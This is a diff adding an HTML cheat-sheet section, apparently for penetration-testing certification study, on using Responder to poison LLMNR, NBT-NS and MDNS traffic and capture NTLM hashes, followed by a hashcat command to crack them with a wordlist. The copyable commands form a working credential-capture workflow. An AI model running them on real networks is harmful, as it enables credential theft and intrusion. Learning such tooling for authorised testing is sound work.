@@ -1,0 +1,28 @@
+<section class="tool-section" id="responder" data-category="Enumeration">
+  <div class="section-header">
+    <div class="section-icon">🎣</div>
+    <div class="section-title-wrap">
+      <div class="section-cat">Enumeration & Credential Capture</div>
+      <h1 class="section-title">Responder</h1>
+      <div class="section-desc">Poison LLMNR, NBT-NS, and MDNS queries to capture NTLMv1/v2 hashes from Windows machines on the local network.</div>
+      <div class="section-badges"><span class="badge badge-cpts">CPTS</span><span class="badge badge-htb">HTB</span><span class="badge badge-pnpt">PNPT</span></div>
+    </div>
+  </div>
+  <div class="alert alert-warn"><span class="alert-icon">⚠️</span><span>Responder only works on the local network segment. Must be run as root. Do NOT run on production networks without explicit permission — it disrupts legitimate traffic.</span></div>
+  <div class="card-grid">
+    <div class="cmd-card" data-cmd="sudo responder -I eth0 -wv" data-desc="Start Responder on interface">
+      <div class="cmd-card-header"><span class="cmd-label">⭐ Start Responder</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'sudo responder -I eth0 -wv')">copy</button></div></div>
+      <div class="cmd-body"><div class="cmd-code">sudo responder -I eth0 -wv</div><div class="cmd-desc">Start poisoning on eth0. <code>-w</code> WPAD proxy server, <code>-v</code> verbose. Hashes saved to <code>/usr/share/responder/logs/</code>. Then crack with hashcat mode 5600.</div></div>
+    </div>
+    <div class="cmd-card" data-cmd="sudo responder -I eth0 -A" data-desc="Analyze mode (passive - no poisoning)">
+      <div class="cmd-card-header"><span class="cmd-label">Analyze Mode (Passive)</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'sudo responder -I eth0 -A')">copy</button></div></div>
+      <div class="cmd-body"><div class="cmd-code">sudo responder -I eth0 -A</div><div class="cmd-desc">Analyze mode — listen only, no poisoning. Use to assess what LLMNR/NBT-NS traffic exists before poisoning. Safer for initial recon.</div></div>
+    </div>
+    <div class="cmd-card" data-cmd="hashcat -m 5600 ntlmv2.hash /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule" data-desc="Crack captured NTLMv2 hashes">
+      <div class="cmd-card-header"><span class="cmd-label">Crack NTLMv2 Hashes</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'hashcat -m 5600 ntlmv2.hash /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule')">copy</button></div></div>
+      <div class="cmd-body"><div class="cmd-code">hashcat -m 5600 ntlmv2.hash \
+  /usr/share/wordlists/rockyou.txt \
+  -r /usr/share/hashcat/rules/best64.rule</div><div class="cmd-desc">Mode 5600 = NTLMv2. Use rules to increase coverage. If cracking fails, consider relay attack instead.</div></div>
+    </div>
+  </div>
+</section>
